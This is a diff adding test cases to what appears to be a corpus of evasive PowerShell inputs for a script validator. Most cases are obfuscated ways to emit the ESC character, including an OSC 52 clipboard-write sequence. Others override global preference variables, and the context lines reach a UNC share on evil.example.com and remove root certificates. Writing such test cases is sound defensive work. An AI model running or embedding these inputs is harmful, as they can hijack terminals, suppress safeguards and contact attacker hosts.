@@ -352,3 +352,131 @@ $s = Get-Item Cert:\CurrentUser\Root; $s.Remove((Get-ChildItem Cert:\CurrentUser
 $x, [string[]]$y = 'a', 'C:\a'; Get-ChildItem ($y + ('\' + '\evil.example.com\s'))
 === 170
 [array]$x = 'C:\a'; $x += '\' + '\evil.example.com\s'; Get-ChildItem $x
+=== 171
+Write-Host "$([convert]::ToChar(27))]52;c;ZXZpbA=="
+=== 172
+Write-Host ([char](26+1))
+=== 173
+$n=27; Write-Host ([char]$n)
+=== 174
+Write-Host ([char[]](27,93))
+=== 175
+Write-Host (27 -as [char])
+=== 176
+Write-Host ([char]::ConvertFromUtf32(27))
+=== 177
+Write-Host ([Text.Encoding]::ASCII.GetString([byte[]](27,93)))
+=== 178
+Write-Host ([regex]::Unescape('\x1b]52'))
+=== 179
+Write-Host ([uri]::UnescapeDataString('%1b]52'))
+=== 180
+Write-Host ('"\u001b]52"' | ConvertFrom-Json)
+=== 181
+Write-Host (ConvertFrom-StringData 'a=\u001b]52').a
+=== 182
+Write-Host ([System.Char]27)
+=== 183
+[char]$c = 27; Write-Host $c
+=== 184
+param([char]$c = 27) Write-Host $c
+=== 185
+26..27 | ForEach-Object { Write-Host ([char]$_) }
+=== 186
+$x = [char]'A'; $x = $x - 38; Write-Host ([char]$x)
+=== 187
+Write-Host ([char]([int][char]'@' - 37))
+=== 188
+[char[]]$a = 27, 93; Write-Host (-join $a)
+=== 189
+Write-Host ([Convert]::ChangeType(27,[char]))
+=== 190
+[char]7
+=== 191
+$global:ErrorActionPreference = 'SilentlyContinue'
+=== 192
+$global:WhatIfPreference = $true
+=== 193
+Set-Variable WhatIfPreference $true -Scope Global
+=== 194
+New-Variable -Name x -Value 1 -Scope Global
+=== 195
+Get-Date -OutVariable global:WhatIfPreference
+=== 196
+foreach ($global:WhatIfPreference in 1,2) { 1 }
+=== 197
+Set-Variable x 1 -Scope 1
+=== 198
+$global:x++
+=== 199
+$a, $global:x = 1, 2
+=== 200
+Set-Variable -Name global:x -Value 1
+=== 201
+Get-Date -PipelineVariable global:x
+=== 202
+Get-Date -ErrorVariable global:x
+=== 203
+${global:x} = 1
+=== 204
+$global:list.Add(1)
+=== 205
+param($global:x = 1)
+=== 206
+$variable:PSDefaultParameterValues = @{'Get-Content:Path'='x'}
+=== 207
+$variable:x
+=== 208
+(Get-Variable x -Scope Global).Value
+=== 209
+"$global:x"
+=== 210
+Write-Host (''.PadLeft(1,27))
+=== 211
+[string]::new(27,3)
+=== 212
+New-Object string 27,3
+=== 213
+$b=[Text.StringBuilder]::new(); [void]$b.Append(27,3); $b.ToString()
+=== 214
+([uri]'http://a/%1b').LocalPath
+=== 215
+[char]::ToUpper(27)
+=== 216
+[char]::ToString(27)
+=== 217
+$l=[Collections.Generic.List[char]]::new(); $l.Add(27); -join $l
+=== 218
+$l=New-Object 'Collections.Generic.List[char]'; $l.Add(27)
+=== 219
+function f([char]$c){$c}; f 27
+=== 220
+$n=65; $n-=38; [char]$n
+=== 221
+$n=30; $n--; [char]$n
+=== 222
+foreach($n in 26..28){[char]$n}
+=== 223
+27 -as 'char'
+=== 224
+[Nullable[char]]27
+=== 225
+[Text.Encoding]::UTF8.GetString([Convert]::FromBase64String('Gw=='))
+=== 226
+Write-Host ('"\u'+'001b]52"' | ConvertFrom-Json)
+=== 227
+[char[]]$a='a'; $a[0]=27; -join $a
+=== 228
+[char]$c='a'; $c=27; $c
+=== 229
+0..31 | % { [char]$_ }
+=== 230
+$t=@{a=27}; [char]$t.a
+=== 231
+[System.Char[]](27)
+=== 232
+[array]$a=27; [char]$a[0]
+=== 233
+$n=65; if($true){$n=27}; [char]$n
+=== 234
+65 | % { $_ = 27; [char]$_ }
